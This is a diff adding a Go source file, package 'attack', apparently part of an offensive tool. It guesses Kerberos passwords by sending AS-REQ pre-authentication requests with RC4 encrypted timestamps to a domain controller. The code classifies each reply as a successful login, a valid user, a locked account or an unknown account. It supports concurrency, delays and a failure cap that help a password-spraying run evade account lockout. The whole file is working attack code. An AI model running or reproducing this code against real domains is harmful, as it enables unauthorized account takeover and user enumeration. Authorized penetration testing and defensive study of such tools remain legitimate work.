@@ -1,0 +1,105 @@
+package attack
+
+import (
+	"time"
+
+	"github.com/fecailabs/hark/internal/engine"
+	"github.com/fecailabs/hark/internal/kcrypto"
+	"github.com/fecailabs/hark/internal/kdc"
+	"github.com/fecailabs/hark/internal/krb"
+)
+
+type Options struct {
+	Address     string
+	Realm       string
+	Timeout     time.Duration
+	Concurrency int
+	Delay       time.Duration
+	Safe        int
+	Continue    bool
+}
+
+type Target struct {
+	User      string
+	Passwords []string
+}
+
+type Outcome struct {
+	User      string
+	Password  string
+	Success   bool
+	ValidUser bool
+	Locked    bool
+	Unknown   bool
+	Code      int
+	Err       error
+}
+
+func Run(o Options, targets []Target, handle func(Outcome)) {
+	engine.Run(targets, o.Concurrency, 0, func(t Target) {
+		failures := 0
+		for i, password := range t.Passwords {
+			out := attempt(o, t.User, password)
+			handle(out)
+			if out.Err == nil {
+				if out.Success && !o.Continue {
+					return
+				}
+				if out.Locked || out.Unknown {
+					return
+				}
+				failures++
+				if o.Safe > 0 && failures >= o.Safe {
+					return
+				}
+			}
+			if o.Delay > 0 && i < len(t.Passwords)-1 {
+				time.Sleep(o.Delay)
+			}
+		}
+	})
+}
+
+func attempt(o Options, user, password string) Outcome {
+	ntlm := kcrypto.NTLMHash(password)
+	pa, err := kcrypto.EncTimestamp(ntlm, time.Now().UTC())
+	if err != nil {
+		return Outcome{User: user, Password: password, Err: err}
+	}
+	req := krb.ASReq{
+		Realm:    o.Realm,
+		Username: user,
+		ETypes:   []int{krb.ETypeRC4HMAC},
+		Nonce:    engine.Nonce(),
+		PAData:   [][]byte{krb.PAData(krb.PADataEncTimestamp, pa)},
+	}
+	resp, err := kdc.Send(o.Address, o.Timeout, req.Encode())
+	if err != nil {
+		return Outcome{User: user, Password: password, Err: err}
+	}
+	reply, err := krb.ParseReply(resp)
+	if err != nil {
+		return Outcome{User: user, Password: password, Err: err}
+	}
+	return classify(user, password, reply)
+}
+
+func classify(user, password string, reply krb.Reply) Outcome {
+	o := Outcome{User: user, Password: password}
+	if reply.IsASRep {
+		o.Success = true
+		o.ValidUser = true
+		return o
+	}
+	o.Code = reply.ErrorCode
+	switch reply.ErrorCode {
+	case krb.ErrPreAuthFailed, krb.ErrPreAuthRequired:
+		o.ValidUser = true
+	case krb.ErrClientRevoked:
+		o.ValidUser = true
+		o.Locked = true
+	case krb.ErrPrincipalUnknown:
+		o.Unknown = true
+	}
+	return o
+}
